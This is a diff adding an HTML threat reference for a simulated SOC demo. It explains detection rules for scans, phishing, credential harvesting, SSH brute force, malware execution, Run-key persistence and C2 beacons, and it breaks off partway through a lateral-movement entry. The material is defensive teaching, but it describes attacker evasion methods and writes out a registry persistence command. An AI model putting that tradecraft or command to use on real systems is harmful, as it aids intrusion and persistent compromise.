@@ -1,0 +1,1596 @@
+<title>Aegis Threat Manual — every threat the demo can inject</title>
+<style>
+:root{
+  --bg:#EAEEF2; --surface:#FFFFFF; --surface-2:#F3F6F8;
+  --ink:#0E141A; --muted:#55636E; --faint:#7C8A95; --line:#CBD5DD;
+  --accent:#B4530C; --accent-soft:#B4530C14; --accent-line:#B4530C40;
+  --crit:#B3312A; --high:#B4530C; --med:#87671B; --low:#4A6273;
+  --serif:Georgia,"Iowan Old Style","Palatino Linotype",Palatino,"Times New Roman",serif;
+  --sans:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;
+  --mono:"Cascadia Code","JetBrains Mono",Consolas,"SF Mono",Menlo,monospace;
+}
+@media (prefers-color-scheme:dark){
+  :root{
+    --bg:#0C1116; --surface:#121A21; --surface-2:#0F171D;
+    --ink:#DCE4EA; --muted:#8A9AA6; --faint:#6B7C89; --line:#22303B;
+    --accent:#E8933C; --accent-soft:#E8933C1A; --accent-line:#E8933C40;
+    --crit:#F2685E; --high:#E8933C; --med:#D6B355; --low:#7E97A8;
+  }
+}
+:root[data-theme="dark"]{
+  --bg:#0C1116; --surface:#121A21; --surface-2:#0F171D;
+  --ink:#DCE4EA; --muted:#8A9AA6; --faint:#6B7C89; --line:#22303B;
+  --accent:#E8933C; --accent-soft:#E8933C1A; --accent-line:#E8933C40;
+  --crit:#F2685E; --high:#E8933C; --med:#D6B355; --low:#7E97A8;
+}
+:root[data-theme="light"]{
+  --bg:#EAEEF2; --surface:#FFFFFF; --surface-2:#F3F6F8;
+  --ink:#0E141A; --muted:#55636E; --faint:#7C8A95; --line:#CBD5DD;
+  --accent:#B4530C; --accent-soft:#B4530C14; --accent-line:#B4530C40;
+  --crit:#B3312A; --high:#B4530C; --med:#87671B; --low:#4A6273;
+}
+*{box-sizing:border-box;margin:0;padding:0}
+body{background:var(--bg);color:var(--ink);font-family:var(--sans);font-size:16px;line-height:1.6;-webkit-font-smoothing:antialiased}
+a{color:var(--accent)}
+code,kbd{font-family:var(--mono)}
+
+/* ---------- masthead ---------- */
+.mast{border-bottom:1px solid var(--line);background:var(--surface)}
+.mast-in{max-width:1280px;margin:0 auto;padding:26px 26px 22px}
+.kicker{font-family:var(--mono);font-size:11px;letter-spacing:.22em;text-transform:uppercase;color:var(--accent);margin-bottom:12px}
+h1{font-family:var(--serif);font-size:clamp(28px,4.2vw,44px);line-height:1.1;font-weight:700;text-wrap:balance;letter-spacing:-.01em}
+.dek{color:var(--muted);max-width:64ch;margin-top:12px}
+.mast-meta{display:flex;gap:10px;flex-wrap:wrap;margin-top:18px}
+.tag{font-family:var(--mono);font-size:11px;padding:4px 10px;border:1px solid var(--line);border-radius:2px;color:var(--muted);background:var(--surface-2)}
+.tag b{color:var(--ink);font-weight:600}
+
+/* ---------- shell ---------- */
+.shell{max-width:1280px;margin:0 auto;padding:0 26px 80px;display:grid;grid-template-columns:266px 1fr;gap:34px;align-items:start}
+@media(max-width:900px){.shell{grid-template-columns:1fr;gap:20px}}
+
+/* ---------- index rail ---------- */
+.rail{position:sticky;top:18px;padding-top:26px}
+@media(max-width:900px){.rail{position:static;padding-top:18px}}
+.rail-search{width:100%;font-family:var(--sans);font-size:14px;padding:9px 11px;border:1px solid var(--line);border-radius:3px;background:var(--surface);color:var(--ink);margin-bottom:16px}
+.rail-search:focus{outline:2px solid var(--accent-line);outline-offset:1px;border-color:var(--accent)}
+.phase{margin-bottom:16px}
+.phase-h{font-family:var(--mono);font-size:10px;letter-spacing:.16em;text-transform:uppercase;color:var(--faint);padding:0 0 6px;border-bottom:1px solid var(--line);margin-bottom:7px;display:flex;justify-content:space-between}
+.tnav{display:block;width:100%;text-align:left;font-family:var(--mono);font-size:12.5px;line-height:1.35;padding:6px 8px;border:0;border-left:2px solid transparent;background:none;color:var(--muted);cursor:pointer}
+.tnav:hover{color:var(--ink);background:var(--surface-2)}
+.tnav[aria-current="true"]{color:var(--accent);border-left-color:var(--accent);background:var(--accent-soft);font-weight:600}
+.tnav .n{display:block;font-family:var(--sans);font-size:11px;color:var(--faint);margin-top:1px}
+.tnav[aria-current="true"] .n{color:var(--accent)}
+.rail-foot{font-size:12px;color:var(--faint);border-top:1px solid var(--line);padding-top:12px;margin-top:8px}
+
+/* ---------- page ---------- */
+main{padding-top:26px;min-width:0}
+.page{background:var(--surface);border:1px solid var(--line);border-radius:4px;overflow:hidden}
+.page-head{padding:22px 26px;border-bottom:1px solid var(--line);background:var(--surface-2)}
+.rulename{font-family:var(--mono);font-size:clamp(17px,2.4vw,23px);font-weight:600;letter-spacing:-.01em;word-break:break-word}
+.subline{color:var(--muted);margin-top:8px;max-width:70ch}
+.chips{display:flex;gap:7px;flex-wrap:wrap;margin-top:14px}
+.chip{font-family:var(--mono);font-size:11px;padding:3px 9px;border-radius:2px;border:1px solid var(--line);color:var(--muted);background:var(--surface)}
+.chip.att{border-color:var(--accent-line);color:var(--accent);background:var(--accent-soft)}
+.chip.sev-critical{border-color:var(--crit);color:var(--crit)}
+.chip.sev-high{border-color:var(--high);color:var(--high)}
+.chip.sev-medium{border-color:var(--med);color:var(--med)}
+.chip.sev-low{border-color:var(--low);color:var(--low)}
+
+.sec{padding:22px 26px;border-bottom:1px solid var(--line)}
+.sec:last-child{border-bottom:0}
+.sec-h{font-family:var(--mono);font-size:10.5px;letter-spacing:.16em;text-transform:uppercase;color:var(--faint);margin-bottom:11px}
+.sec p{max-width:68ch;margin-bottom:11px}
+.sec p:last-child{margin-bottom:0}
+.sec h4{font-family:var(--serif);font-size:16px;margin:16px 0 7px}
+ul.tight{margin:0 0 11px 19px;max-width:66ch}
+ul.tight li{margin-bottom:5px}
+
+pre{background:var(--surface-2);border:1px solid var(--line);border-left:2px solid var(--accent);border-radius:3px;padding:13px 15px;overflow-x:auto;font-family:var(--mono);font-size:12.5px;line-height:1.55;color:var(--ink)}
+pre .c{color:var(--faint)}
+.cap{font-family:var(--mono);font-size:11px;color:var(--faint);margin:7px 0 0}
+.path{font-family:var(--mono);font-size:12px;background:var(--accent-soft);border:1px solid var(--accent-line);border-radius:2px;padding:1px 6px;color:var(--accent);white-space:nowrap}
+
+table{width:100%;border-collapse:collapse;font-size:13.5px}
+th{text-align:left;font-family:var(--mono);font-size:10.5px;letter-spacing:.1em;text-transform:uppercase;color:var(--faint);font-weight:500;padding:6px 9px;border-bottom:1px solid var(--line)}
+td{padding:8px 9px;border-bottom:1px solid var(--line);vertical-align:top}
+td.m{font-family:var(--mono);font-size:12.5px;font-variant-numeric:tabular-nums;white-space:nowrap}
+tr:last-child td{border-bottom:0}
+.tw{overflow-x:auto}
+
+.flow{display:flex;flex-wrap:wrap;gap:0;align-items:stretch;margin:6px 0 4px}
+.flow .st{font-family:var(--mono);font-size:11px;padding:6px 11px;border:1px solid var(--line);border-right:0;color:var(--muted);background:var(--surface-2);display:flex;align-items:center}
+.flow .st:last-child{border-right:1px solid var(--line)}
+.flow .st.hit{color:var(--accent);border-color:var(--accent-line);background:var(--accent-soft);font-weight:600}
+
+.note{border-left:2px solid var(--accent);background:var(--accent-soft);padding:11px 15px;font-size:14px;color:var(--muted);max-width:70ch}
+.note b{color:var(--ink)}
+
+.pager{display:flex;justify-content:space-between;gap:12px;padding:16px 26px;background:var(--surface-2)}
+.pg{font-family:var(--mono);font-size:12px;color:var(--muted);background:none;border:1px solid var(--line);border-radius:2px;padding:7px 12px;cursor:pointer;max-width:47%;text-align:left;overflow:hidden;text-overflow:ellipsis;white-space:nowrap}
+.pg:hover{border-color:var(--accent);color:var(--accent)}
+.pg:disabled{opacity:.35;cursor:default}
+button:focus-visible,.tnav:focus-visible{outline:2px solid var(--accent);outline-offset:1px}
+@media(prefers-reduced-motion:no-preference){.page{animation:fade .22s ease-out}}
+@keyframes fade{from{opacity:0;transform:translateY(4px)}to{opacity:1;transform:none}}
+
+/* ---------- architecture diagram ---------- */
+.diagwrap{display:grid;grid-template-columns:minmax(0,1fr) 296px;border:1px solid var(--line);border-radius:2px;overflow:hidden;background:var(--surface)}
+@media(max-width:860px){.diagwrap{grid-template-columns:minmax(0,1fr)}}
+.diagcanvas{background:var(--surface-2);min-width:0;overflow-x:auto}
+.diagcanvas svg{display:block;width:100%;min-width:640px;height:auto}
+.nodeg{cursor:pointer}
+.nodeg .box{fill:var(--surface);stroke:var(--line);stroke-width:1.2}
+.nodeg:hover .box{stroke:var(--muted)}
+.nodeg.on .box{stroke:var(--accent);stroke-width:2;fill:var(--accent-soft)}
+.nodeg:focus{outline:none}
+.nodeg:focus-visible .box{stroke:var(--accent);stroke-width:2}
+.nodeg .nl{fill:var(--ink);font:600 11.5px var(--mono)}
+.nodeg .ns{fill:var(--faint);font:9.5px var(--mono)}
+.nodeg .bar{fill:var(--muted)}
+.nodeg.k-bad .bar{fill:var(--crit)}
+.nodeg.k-crown .bar{fill:var(--high)}
+.nodeg.k-sensor .bar,.nodeg.k-aegis .bar{fill:var(--accent)}
+.nodeg.k-cloud .bar{fill:var(--low)}
+.edgeg .ln{stroke:var(--line);stroke-width:1.5;fill:none;marker-end:url(#ah)}
+.edgeg .el{fill:var(--faint);font:9.5px var(--mono)}
+.edgeg.plain{pointer-events:none}
+.edgeg.on-able{cursor:pointer}
+.edgeg.on-able .hit{stroke:transparent;stroke-width:16;fill:none}
+.edgeg.on-able:hover .ln,.edgeg.on-able.on .ln{stroke:var(--accent);stroke-width:2.2;marker-end:url(#ahx)}
+.edgeg.on-able:hover .el,.edgeg.on-able.on .el{fill:var(--accent)}
+.edgeg.on-able:focus{outline:none}
+.edgeg.on-able:focus-visible .ln{stroke:var(--accent);stroke-width:2.2}
+.diagside{border-left:1px solid var(--line);padding:15px 17px 17px;min-width:0}
+@media(max-width:860px){.diagside{border-left:0;border-top:1px solid var(--line)}}
+.diagside .kindtag{font-family:var(--mono);font-size:9.5px;letter-spacing:.06em;text-transform:uppercase;color:var(--faint);display:block;margin-bottom:5px}
+.diagside h5{font:600 13.5px var(--sans);color:var(--ink);margin-bottom:7px;line-height:1.3}
+.diagside .role{font-size:12.5px;line-height:1.6;color:var(--muted);margin-bottom:11px}
+.diagside pre{font-size:10.5px;line-height:1.55;padding:10px 11px;max-height:275px;overflow:auto;margin:0}
+.diaghint{grid-column:1/-1;border-top:1px solid var(--line);background:var(--surface-2);padding:8px 16px;font-family:var(--mono);font-size:10px;color:var(--faint)}
+.diaglegend{display:flex;gap:14px;flex-wrap:wrap;font-family:var(--mono);font-size:10px;color:var(--faint);margin-top:9px}
+.diaglegend i{display:inline-block;width:8px;height:8px;border-radius:1px;margin-right:5px;vertical-align:0}
+</style>
+
+<header class="mast">
+  <div class="mast-in">
+    <div class="kicker">Aegis SOC Triage · Threat Reference</div>
+    <h1>Every threat this demo can inject, and how each one actually works</h1>
+    <p class="dek">Aegis simulates a security operations centre. Clicking <b>Inject</b> replays a scripted attack as sensor telemetry — no malware, no exploit code, nothing executes. This manual documents each detection rule the demo can raise: what the technique is, how it looks on the network, how an attacker engineers it, and exactly which file in the repo turns it into an incident.</p>
+    <div class="mast-meta">
+      <span class="tag"><b>14</b> injectable rules</span>
+      <span class="tag"><b>20</b> rules in the ATT&amp;CK map</span>
+      <span class="tag"><b>4</b> attack scenarios</span>
+      <span class="tag"><b>4</b> sensor types</span>
+    </div>
+  </div>
+</header>
+
+<div class="shell">
+  <nav class="rail" aria-label="Threat index">
+    <input id="q" class="rail-search" type="search" placeholder="Filter threats…" aria-label="Filter threats">
+    <div id="nav"></div>
+    <p class="rail-foot">Ordered by kill-chain phase, not alphabetically — an intrusion moves top to bottom.</p>
+  </nav>
+  <main><div id="page"></div></main>
+</div>
+
+<script>
+const T = [
+/* ============================ RECON / INITIAL ACCESS ============================ */
+{
+ id:"PORT_SCAN_INTERNAL", tactic:"Discovery", att:"T1046", attName:"Network Service Discovery",
+ sensor:"IDS", sev:"low", scenarios:["noise_and_edges"],
+ title:"Internal port scan",
+ summary:"Something is systematically knocking on ports across an internal subnet to find out what is listening. It is the reconnaissance step that precedes almost everything else — but it is also what every legitimate vulnerability scanner and monitoring agent does, which is precisely why the demo uses it as the <em>benign</em> case.",
+ wire:`A scan is a burst of connection attempts with a distinctive shape. The classic TCP SYN sweep sends a SYN to each candidate port and never completes the handshake:
+
+<span class="c">attacker            target
+   │── SYN ──────────▶│   port 22   → SYN/ACK  (open)
+   │◀───── SYN/ACK ───│
+   │   (no ACK sent — half-open)
+   │── SYN ──────────▶│   port 23   → RST      (closed)
+   │── SYN ──────────▶│   port 445  → SYN/ACK  (open)</span>
+
+The tell is not any single packet — each one is legal TCP — but the <b>ratio and rate</b>: one source touching many destination ports in a short window, with far more SYNs than completed sessions. An IDS sensor sitting on a span port counts flows per source and fires when the fan-out crosses a threshold.`,
+ code:`Conceptually a scanner is a loop over a port list with a very short timeout, run concurrently so the whole subnet completes in seconds. Tools like nmap add refinements that change the network signature:
+
+<ul class="tight">
+<li><b>SYN / half-open</b> — never completes the handshake, so the connection is often not logged by the target application.</li>
+<li><b>Timing templates</b> — deliberately slowing to one probe every few seconds to stay under a rate threshold.</li>
+<li><b>Decoys and fragmentation</b> — spoofing extra source addresses or splitting probes across IP fragments to confuse simple signatures.</li>
+</ul>
+
+None of this is implemented in Aegis. The demo emits the <em>observation</em> a sensor would have produced.`,
+ payload:`{
+  "sensor":   "suricata-core-1",
+  "event_id": "ids-90001",
+  "signature":"PORT_SCAN_INTERNAL",
+  "msg":      "TCP SYN sweep 10.0.0.0/24 from SaaS monitor",
+  "src_ip":   "203.0.113.5",
+  "dst_ip":   "10.0.4.10",
+  "dest_host":"vpn-gw-01.corp.local",
+  "severity": "low",
+  "ts":       "@now"
+}`,
+ detect:`The normalizer keeps <code>src_ip</code> as an indicator only if it is <b>public</b> — RFC 1918 addresses are dropped, because enriching <code>10.0.0.4</code> against VirusTotal is meaningless. Enrichment returns a clean reputation for this address, the correlation policy sees no hot indicator and no high-signal rule, and therefore <b>refuses to open an incident</b>: it stays a standalone alert.`,
+ why:`This is the rule that proves the pipeline exercises judgement. A triage system that turns every scan into an incident is worse than useless — it buries the real one. In the demo the scanning address is a SaaS monitoring vendor with a clean reputation, so Aegis correctly leaves it alone.`,
+ fp:"Vulnerability scanners (Nessus, Qualys), asset-discovery agents, and load balancers health-checking a pool all look identical on the wire. Tuning is by source: known scanner IPs are allow-listed rather than the rule being disabled."
+},
+{
+ id:"PHISHING_REPORTED", tactic:"Initial Access", att:"T1566.002", attName:"Spearphishing Link",
+ sensor:"Phishing report", sev:"low", scenarios:["phishing_campaign"],
+ title:"User-reported phishing email",
+ summary:"An employee pressed the “Report phishing” button in their mail client. Nobody has clicked anything yet — this is the cheapest and most valuable telemetry a SOC gets, because a human noticed something a filter missed.",
+ wire:`Nothing malicious has traversed the network at this point; the signal is the mail itself. The forensic value sits in headers a sensor can parse:
+
+<span class="c">Return-Path: &lt;billing@invoice-secure-portal.example&gt;
+Received:    from mail-relay-eu7.example (198.51.100.x)
+SPF:         fail   (domain does not authorise sender IP)
+DKIM:        none
+DMARC:       fail
+From:        "Accounts Payable" &lt;billing@invoice-secure-portal.example&gt;</span>
+
+The three authentication verdicts — <b>SPF</b> (is this IP allowed to send for that domain), <b>DKIM</b> (is the signature valid), <b>DMARC</b> (what to do when either fails) — plus the age of the sending domain are the strongest early indicators.`,
+ code:`A phishing campaign is mostly infrastructure, not code: register a lookalike domain, stand up a mail relay, and clone a login page. The engineering effort goes into evasion — URL shorteners and open redirects to hide the destination, per-recipient links so one report does not burn the campaign, and page kits that proxy the real login in real time to capture multi-factor codes.
+
+Two identical reports arriving from different mailboxes, as in this scenario, is the signature of a <b>campaign</b> rather than a one-off.`,
+ payload:`{
+  "report_id":  "ph-2211",
+  "mailbox":    "mbx:l.moreau@corp.example",
+  "sender":     "billing@invoice-secure-portal.example",
+  "subject":    "Overdue invoice — action required",
+  "urls":       ["https://corp-sso-verify.example/login"],
+  "attachment_sha256": null,
+  "reported_at":"@now"
+}`,
+ detect:`The normalizer explodes one report into four indicator types: the <b>sender address</b>, the <b>sender domain</b> (split from the address), every <b>URL</b>, and any <b>attachment hash</b>. Each is enriched independently. Because two reports name the same sender, correlation joins them into a single incident on the shared indicator rather than raising two.`,
+ why:`The demo fires this rule twice from different mailboxes to demonstrate indicator-based correlation — the mechanism that collapses a hundred alerts into one incident.",`,
+ fp:"Legitimate bulk senders (invoicing platforms, HR tools) get reported constantly. Reputation and domain age separate them; a report is evidence, not a verdict."
+},
+{
+ id:"CREDENTIAL_PHISH_CLICK", tactic:"Initial Access", att:"T1566.002 · T1556", attName:"Spearphishing Link → Modify Authentication Process",
+ sensor:"Phishing report", sev:"high", scenarios:["phishing_campaign"],
+ title:"Phishing link clicked — credentials likely captured",
+ summary:"The same email, but this time the proxy log shows the user actually visited the credential-harvesting page. The incident has changed character: this is no longer a suspicious message, it is a probable account compromise with a clock running.",
+ wire:`The click produces a normal-looking HTTPS session to an attacker-controlled host. TLS hides the content, so detection leans on the metadata:
+
+<span class="c">GET https://corp-sso-verify.example/login
+  ├─ DNS: corp-sso-verify.example → 192.0.2.146   (domain age: 3 days)
+  ├─ TLS SNI: corp-sso-verify.example             (visible even under TLS)
+  ├─ certificate: Let's Encrypt, issued 3 days ago
+  └─ POST /login  (credentials submitted)</span>
+
+Modern adversary-in-the-middle kits proxy the genuine identity provider, so the victim sees a real login flow and the attacker captures the <b>session cookie</b> — which is why resetting the password alone is not sufficient remediation.`,
+ code:`The harvesting page is ordinary web code: a form that POSTs to the attacker's collector and then 302-redirects to the real site so the victim assumes a mistyped password. AiTM frameworks go further, relaying each request to the genuine provider so multi-factor prompts succeed and the resulting session token is stolen.
+
+The defensive consequence is what matters here: <b>revoke sessions, not just passwords.</b>`,
+ payload:`{
+  "report_id":  "ph-2213",
+  "mailbox":    "mbx:a.osei@corp.example",
+  "sender":     "billing@invoice-secure-portal.example",
+  "urls":       ["https://corp-sso-verify.example/login"],
+  "clicked":    true,
+  "click_rule": "CREDENTIAL_PHISH_CLICK",
+  "reported_at":"@now"
+}`,
+ detect:`<code>click_rule</code> overrides the default rule name, and <code>clicked: true</code> raises the source severity hint to <em>high</em>. The rule carries two ATT&amp;CK techniques, so the incident registers in both <b>initial-access</b> and <b>credential-access</b> — which is what routes it to the identity queue instead of general triage.`,
+ why:`It is the pivot point of the phishing scenario: the moment reconnaissance becomes compromise. Watch the queue change from <code>soc-l1</code> to <code>identity</code>.`,
+ fp:"Security-awareness training simulations generate identical telemetry. Mature SOCs exclude the simulation platform's domains at the sensor."
+},
+{
+ id:"CONSOLE_LOGIN_ANOMALY", tactic:"Initial Access", att:"T1078.004", attName:"Valid Accounts: Cloud Accounts",
+ sensor:"Cloud audit", sev:"medium", scenarios:["phishing_campaign"],
+ title:"Anomalous cloud console sign-in",
+ summary:"A successful sign-in to the cloud console that does not fit the account's pattern — unfamiliar source address, unusual region, odd hour. Nothing is technically broken: the credentials were correct. That is exactly what makes stolen-credential access hard.",
+ wire:`This is an API event, not a packet capture. The control plane records every authenticated action:
+
+<span class="c">CloudTrail record
+  eventName:     ConsoleLogin
+  userIdentity:  a.osei
+  sourceIPAddress: 192.0.2.146      ← same host as the phishing page
+  awsRegion:     eu-west-9          ← account normally operates eu-west-1
+  MFAUsed:       No
+  responseElements: { ConsoleLogin: "Success" }</span>
+
+The decisive field is <code>sourceIPAddress</code>. It matches the infrastructure from the phishing step — which is how two unrelated-looking alerts become one story.`,
+ code:`Once credentials are captured, using them requires no exploit at all: the attacker signs in through the same portal a legitimate user would. Tooling is limited to session-cookie replay or standard cloud SDK calls with the stolen key.
+
+Because there is no malware, endpoint detection sees nothing. Cloud audit logs are the only witness — which is why the next technique in this chain is disabling them.`,
+ payload:`{
+  "provider": "aws",
+  "event_id": "ct-99120",
+  "rule":     "CONSOLE_LOGIN_ANOMALY",
+  "principal":"a.osei",
+  "source_ip":"192.0.2.146",
+  "resource": "console",
+  "region":   "eu-west-9",
+  "time":     "@now"
+}`,
+ detect:`For cloud events the normalizer maps <code>principal</code> to the asset when the resource is not itself an object, and keeps <code>source_ip</code> as an indicator. That IP was already enriched during the phishing step, so its reputation is cached — and correlation attaches this alert to the existing incident on the <b>shared indicator</b>.`,
+ why:`It demonstrates cross-domain correlation: an email-security signal and a cloud-identity signal, minutes apart, joined by one IP address. Analysts miss this join constantly because the two live in different consoles.`,
+ fp:"Travel, VPN exits, and new offices produce the same anomaly. Impossible-travel logic (T1078, also in the map) is the usual refinement."
+},
+
+/* ============================ CREDENTIAL ACCESS ============================ */
+{
+ id:"SSH_BRUTE_FORCE", tactic:"Credential Access", att:"T1110", attName:"Brute Force",
+ sensor:"IDS", sev:"medium", scenarios:["ransomware_precursor"],
+ title:"SSH brute-force against an exposed gateway",
+ summary:"A remote host is guessing username and password pairs against an internet-facing SSH service. Unglamorous and enormously effective: exposed SSH and RDP remain among the most common initial-access routes for ransomware crews.",
+ wire:`Each attempt is a complete TCP session on port 22 that fails authentication and tears down:
+
+<span class="c">203.0.113.99 ──▶ 10.0.4.10:22   SYN
+             ◀── SYN/ACK
+             ──▶ SSH-2.0 banner exchange, KEX
+             ──▶ auth attempt: root / 123456
+             ◀── failure
+             ──▶ FIN          × 84 in 90 seconds</span>
+
+Because SSH encrypts after the handshake, an IDS cannot read the passwords. It counts <b>failed-auth sessions per source per minute</b> — the rate and the repetition are the signature. Distributed campaigns spread attempts across many source IPs to defeat exactly this counting.`,
+ code:`A credential-stuffing tool is a queue of candidate pairs fed through parallel SSH clients, with retry and back-off. The interesting engineering is in evasion and in the <b>word list</b> — credentials from prior breaches succeed far more often than random guessing, because passwords get reused.
+
+Rate limiting, key-only authentication, and lockouts break the technique outright; that is why brute force succeeding at all usually indicates a configuration failure.`,
+ payload:`{
+  "sensor":   "suricata-dmz-1",
+  "event_id": "ids-88411",
+  "signature":"SSH_BRUTE_FORCE",
+  "msg":      "84 failed SSH logins in 90s",
+  "src_ip":   "203.0.113.99",
+  "dst_ip":   "10.0.4.10",
+  "dest_host":"vpn-gw-01.corp.local",
+  "severity": "medium",
+  "ts":       "@now"
+}`,
+ detect:`<code>dest_host</code> resolves to the <code>vpn-gw-01</code> asset (criticality 4, DMZ zone) and <code>src_ip</code> becomes a public indicator. The offline intel pack scores <code>203.0.113.99</code> at 88 — <em>ssh-bruteforce, scanner</em> — which clears the reputation threshold and lets correlation open an incident.`,
+ why:`It is step one of the ransomware chain and the anchor for everything after it: the same source address reappears, so later alerts attach to this incident rather than starting new ones.`,
+ fp:"A misconfigured backup job or an expired service credential produces identical failure bursts from an internal address — usually distinguishable by source reputation and whether the source is internal."
+},
+
+/* ============================ EXECUTION / PERSISTENCE ============================ */
+{
+ id:"MALWARE_EXECUTION", tactic:"Execution", att:"T1204.002", attName:"User Execution: Malicious File",
+ sensor:"EDR", sev:"high", scenarios:["ransomware_precursor","noise_and_edges"],
+ title:"Malicious binary executed on an endpoint",
+ summary:"An endpoint agent saw a process start that it judged malicious — by file hash, by signature, or by behaviour. This is the moment attacker code first runs inside the estate.",
+ wire:`Execution itself is local and leaves no packet, so the network view is the <em>context</em> around it: the download that delivered the file, and the callback that follows.
+
+<span class="c">t-0   HTTPS GET  cdn-updates-cache.example/flashupdate.msi   (delivery)
+t+0   process start: update_helper.exe  ← EDR event, no packet
+t+30s DNS + TLS to 203.0.113.66                        (the beacon)</span>
+
+The file path is itself evidence: <code>AppData\\Local\\Temp</code> is a normal write target for a browser download and a very abnormal place to run a signed application from.`,
+ code:`Delivery and execution are separate problems for an attacker. A dropper is typically small, obfuscated, and does little except fetch the real payload — keeping the file that touches disk uninteresting to signature scanners. Common engineering moves:
+
+<ul class="tight">
+<li><b>Packing / crypting</b> so the on-disk bytes differ every build and hash-based detection fails.</li>
+<li><b>Living off the land</b> — driving <code>powershell</code>, <code>rundll32</code> or <code>mshta</code> so no unusual binary appears at all.</li>
+<li><b>Reflective loading</b> — mapping the payload directly into memory so nothing is written to disk.</li>
+</ul>
+
+Which is why modern EDR watches <em>behaviour</em> — what a process does — rather than only what it is.`,
+ payload:`{
+  "sensor_id":  "edr-4471",
+  "host":       "ws-emea-207",
+  "rule":       "MALWARE_EXECUTION",
+  "process":    "C:\\\\Users\\\\d.keller\\\\AppData\\\\Local\\\\Temp\\\\update_helper.exe",
+  "sha256":     "9f2c6a41d5e88f0d0f3a7c2be1b9455fbb1c9f30aa17c9db41e0b5a2f6f7c3de",
+  "user":       "d.keller",
+  "detected_at":"@now"
+}`,
+ detect:`<code>sha256</code> becomes a <b>hash</b> indicator and is enriched exactly like an IP or domain: VirusTotal if a key is configured, otherwise the bundled intel pack. The pack scores this hash 91 — <em>stealer, loader family</em>. <code>host</code> maps to the workstation asset, so the alert lands on the same machine as the beacon and correlates.`,
+ why:`It appears in <b>two</b> scenarios deliberately. In the ransomware chain it is a genuine loader; in <code>noise_and_edges</code> the same rule fires on the <b>EICAR test file</b> — the industry-standard harmless string every scanner agrees to flag — so you can watch identical rules produce different verdicts once intel is applied.`,
+ fp:"Developer tooling, installers, and self-extracting archives execute from temp directories constantly. Hash reputation and code signing carry most of the decision."
+},
+{
+ id:"PERSISTENCE_RUNKEY", tactic:"Persistence", att:"T1547.001", attName:"Registry Run Keys / Startup Folder",
+ sensor:"EDR", sev:"medium", scenarios:["ransomware_precursor"],
+ title:"Autorun registry key written",
+ summary:"Something registered itself to launch at every sign-in. Persistence is what converts a single execution into an ongoing foothold that survives reboots and casual clean-up.",
+ wire:`No network traffic at all — this is a local registry write, visible only to an endpoint agent:
+
+<span class="c">reg.exe add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run
+        /v updhlp
+        /d "C:\\Users\\d.keller\\AppData\\Local\\Temp\\update_helper.exe"</span>
+
+<code>HKCU</code> (current user) needs no administrator rights, which is why it is preferred over the machine-wide <code>HKLM</code> hive early in an intrusion.`,
+ code:`Persistence is a design decision about trade-offs, and there are dozens of mechanisms: Run keys, scheduled tasks, services, WMI event subscriptions, COM hijacks, startup folder shortcuts. Attackers choose along two axes — <b>privilege required</b> and <b>how noisy it is</b>. Run keys are the beginner's choice: trivial to write, trivial to spot.
+
+The value to a defender is that persistence is a <em>commitment</em>. It leaves a durable artefact on disk that survives the process, so it is often the most reliable thing to hunt for retrospectively.`,
+ payload:`{
+  "sensor_id":  "edr-4471",
+  "host":       "ws-emea-207",
+  "rule":       "PERSISTENCE_RUNKEY",
+  "process":    "reg.exe add HKCU\\\\...\\\\Run /v updhlp",
+  "sha256":     null,
+  "user":       "d.keller",
+  "detected_at":"@now"
+}`,
+ detect:`<code>sha256</code> is <code>null</code> here, so this alert contributes <b>no indicator</b> — it correlates purely on the <b>asset</b>. That is the second correlation path in the policy: same host, open incident, attach. It also proves enrichment degrades gracefully when there is nothing to enrich.`,
+ why:`It adds the <code>persistence</code> tactic to the incident's kill chain. Watch the chain rail fill in: credential-access → command-and-control → execution → persistence — breadth across tactics is itself a severity signal in the scoring model.`,
+ fp:"Legitimate software registers autoruns during installation. Context — which process wrote the key, and whether the target binary is signed — is what separates them."
+},
+
+/* ============================ C2 / LATERAL ============================ */
+{
+ id:"C2_BEACON_DETECTED", tactic:"Command & Control", att:"T1071", attName:"Application Layer Protocol",
+ sensor:"IDS", sev:"high", scenarios:["ransomware_precursor"],
+ title:"Command-and-control beacon",
+ summary:"An internal host is calling out to an external server at a suspiciously regular interval. The compromised machine is now taking orders — this is the difference between an infection and an active intrusion with a human on the other end.",
+ wire:`A beacon is defined by its <b>rhythm</b>, not its content. Implants sleep, wake, ask for instructions, and sleep again:
+
+<span class="c">10.0.9.207 ──▶ 203.0.113.66:443   60s  ± 8% jitter
+           ──▶ 203.0.113.66:443   61.2s
+           ──▶ 203.0.113.66:443   57.9s
+           ──▶ 203.0.113.66:443   62.4s
+   payload: small, uniform (~1–2 KB), TLS-encrypted</span>
+
+Detection is statistical: cluster connections by source/destination pair and measure the variance of inter-arrival times. Humans and applications browse in bursts with high variance; implants tick. Jitter is added precisely to blur this, so sensors look at the <em>distribution</em> over hours rather than individual gaps.`,
+ code:`A beacon loop is conceptually trivial — sleep, poll a task endpoint, execute, report, repeat — and the engineering effort goes almost entirely into blending in:
+
+<ul class="tight">
+<li><b>Jitter</b> — randomising the sleep by a percentage so intervals are not exactly uniform.</li>
+<li><b>Malleable profiles</b> — shaping requests to imitate a legitimate service's URIs, headers and cookies.</li>
+<li><b>Domain fronting / CDN abuse</b> — so the SNI shows a reputable domain while the real destination differs.</li>
+<li><b>Long sleeps</b> — hours between check-ins, trading responsiveness for stealth.</li>
+</ul>`,
+ payload:`{
+  "sensor":   "suricata-core-2",
+  "event_id": "ids-88437",
+  "signature":"C2_BEACON_DETECTED",
+  "msg":      "Periodic beacon 60s jitter 8% to known C2",
+  "src_ip":   "10.0.9.207",
+  "dst_ip":   "203.0.113.66",
+  "dest_host":"ws-emea-207",
+  "severity": "high",
+  "ts":       "@now"
+}`,
+ detect:`The internal <code>src_ip</code> is discarded as private; the external <code>dst_ip</code> is kept and enriched, scoring 92 in the intel pack — <em>botnet-c2, cobalt-strike</em>. Because <code>C2_BEACON_DETECTED</code> is on the high-signal rule list, this alert alone is enough to open an incident even before reputation is considered.`,
+ why:`Its reputation score is what later drives the containment proposal: any IP indicator at or above 70 generates a <code>block_ip</code> playbook, which is the action waiting for your approval.`,
+ fp:"Software update checks, telemetry agents, and monitoring pollers all beacon on a timer. Destination reputation is the separator — the pattern alone is not enough."
+},
+{
+ id:"LATERAL_SMB_ADMIN", tactic:"Lateral Movement", att:"T1021.002", attName:"SMB / Windows Admin Shares",
+ sensor:"IDS", sev:"high", scenarios:["ransomware_precursor"],
+ title:"Lateral movement over administrative shares",
